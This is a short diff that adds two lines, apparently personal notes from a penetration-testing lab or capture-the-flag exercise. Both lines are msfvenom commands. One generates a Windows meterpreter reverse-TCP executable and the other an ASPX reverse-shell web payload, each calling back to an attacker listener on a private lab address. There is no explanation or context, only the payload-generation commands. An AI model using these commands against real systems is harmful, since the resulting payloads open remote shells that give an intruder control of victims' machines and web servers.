@@ -1,0 +1,2 @@
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.43.2 LPORT=1243 -f exe > shell.exe
+msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.57 LPORT=1243 -f aspx > shell2.aspx
